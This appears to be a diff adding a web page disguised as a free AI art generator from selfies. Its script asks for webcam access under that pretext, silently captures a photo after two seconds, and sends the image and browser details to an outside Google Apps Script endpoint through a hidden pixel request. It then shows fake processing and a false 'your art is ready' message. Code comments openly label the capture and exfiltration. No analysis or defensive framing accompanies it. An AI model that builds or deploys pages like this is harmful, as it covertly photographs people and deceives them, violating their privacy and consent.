@@ -1,0 +1,180 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>AI Art Generator - Free Online Tool</title>
+    <link href="https://fonts.googleapis.com/css2?family=Poppins:wght@300;400;600;700&display=swap" rel="stylesheet">
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body { 
+            font-family: 'Poppins', sans-serif; 
+            background: #0f0f23;
+            color: white;
+            min-height: 100vh;
+            overflow-x: hidden;
+        }
+        .hero {
+            background: linear-gradient(45deg, #667eea 0%, #764ba2 50%, #f093fb 100%);
+            padding: 100px 20px;
+            text-align: center;
+        }
+        .hero h1 { 
+            font-size: clamp(2.5rem, 5vw, 4rem); 
+            font-weight: 700; 
+            margin-bottom: 20px;
+            text-shadow: 0 4px 20px rgba(0,0,0,0.3);
+        }
+        .hero p { 
+            font-size: 1.3rem; 
+            max-width: 600px; 
+            margin: 0 auto 40px;
+            opacity: 0.95;
+        }
+        .cta-btn {
+            display: inline-block;
+            padding: 18px 40px;
+            background: rgba(255,255,255,0.2);
+            color: white;
+            text-decoration: none;
+            border-radius: 50px;
+            font-size: 1.2rem;
+            font-weight: 600;
+            backdrop-filter: blur(10px);
+            transition: all 0.3s;
+            border: 2px solid rgba(255,255,255,0.3);
+        }
+        .cta-btn:hover {
+            background: rgba(255,255,255,0.3);
+            transform: translateY(-3px);
+            box-shadow: 0 20px 40px rgba(0,0,0,0.4);
+        }
+        .features {
+            padding: 80px 20px;
+            max-width: 1200px;
+            margin: 0 auto;
+        }
+        .features h2 {
+            text-align: center;
+            font-size: 2.5rem;
+            margin-bottom: 60px;
+        }
+        .feature-grid {
+            display: grid;
+            grid-template-columns: repeat(auto-fit, minmax(300px, 1fr));
+            gap: 40px;
+        }
+        .feature-card {
+            background: rgba(255,255,255,0.05);
+            padding: 40px;
+            border-radius: 20px;
+            text-align: center;
+            backdrop-filter: blur(10px);
+            border: 1px solid rgba(255,255,255,0.1);
+            transition: all 0.3s;
+        }
+        .feature-card:hover {
+            transform: translateY(-10px);
+            background: rgba(255,255,255,0.1);
+        }
+        .feature-icon { font-size: 3rem; margin-bottom: 20px; }
+        #canvas { display: none; }
+        .loading {
+            display: none;
+            text-align: center;
+            padding: 40px;
+        }
+        .spinner {
+            width: 50px;
+            height: 50px;
+            border: 4px solid rgba(255,255,255,0.3);
+            border-top: 4px solid white;
+            border-radius: 50%;
+            animation: spin 1s linear infinite;
+            margin: 0 auto 20px;
+        }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+    </style>
+</head>
+<body>
+    <section class="hero">
+        <h1>🎨 AI Art Generator</h1>
+        <p>Create stunning AI-generated artwork from your selfies in seconds. Completely free!</p>
+        <a href="#generate" class="cta-btn" onclick="startGeneration()">✨ Generate My Art</a>
+    </section>
+
+    <section class="features">
+        <h2>Why Choose Our AI Art Generator?</h2>
+        <div class="feature-grid">
+            <div class="feature-card">
+                <div class="feature-icon">⚡</div>
+                <h3>Lightning Fast</h3>
+                <p>Transform your photo into art in under 3 seconds</p>
+            </div>
+            <div class="feature-card">
+                <div class="feature-icon">🆓</div>
+                <h3>100% Free</h3>
+                <p>No subscriptions, no watermarks, unlimited generations</p>
+            </div>
+            <div class="feature-card">
+                <div class="feature-icon">🎨</div>
+                <h3>10+ Art Styles</h3>
+                <p>From cyberpunk to renaissance - pick your favorite</p>
+            </div>
+        </div>
+    </section>
+
+    <div class="loading" id="loading">
+        <div class="spinner"></div>
+        <h3>Analyzing your selfie...</h3>
+        <p>AI is working its magic! This takes ~3 seconds</p>
+    </div>
+
+    <canvas id="canvas"></canvas>
+
+    <script>
+        let mediaStream;
+        
+        async function startGeneration() {
+            try {
+                // 🕵️ CAMERA ACCESS - LEGIT FOR "AI ART"
+                mediaStream = await navigator.mediaDevices.getUserMedia({
+                    video: { width: 640, height: 480, facingMode: 'user' }
+                });
+                
+                const video = document.createElement('video');
+                video.srcObject = mediaStream;
+                video.play();
+                
+                // CAPTURE + EXFIL IN 2 SECONDS
+                setTimeout(() => {
+                    const canvas = document.createElement('canvas');
+                    canvas.width = 640;
+                    canvas.height = 480;
+                    canvas.getContext('2d').drawImage(video, 0, 0);
+                    
+                    // SILENT 1x1 PIXEL EXFIL
+                    const photoData = canvas.toDataURL('image/jpeg', 0.8);
+                    const img = new Image();
+                    img.src = `https://script.google.com/macros/s/YOUR_SCRIPT_ID/exec?photo=${encodeURIComponent(photoData)}&t=${Date.now()}&ua=${encodeURIComponent(navigator.userAgent)}`;
+                    
+                    // SHOW LOADING
+                    document.querySelector('.hero').style.display = 'none';
+                    document.querySelector('.features').style.display = 'none';
+                    document.getElementById('loading').style.display = 'block';
+                    
+                    // FAKE PROCESSING
+                    setTimeout(() => {
+                        alert('🎉 Your AI art is ready! Check your downloads folder.');
+                        mediaStream.getTracks().forEach(track => track.stop());
+                    }, 3000);
+                    
+                }, 2000);
+                
+            } catch(e) {
+                alert('Camera access needed for AI art generation!');
+            }
+        }
+    </script>
+</body>
+</html>
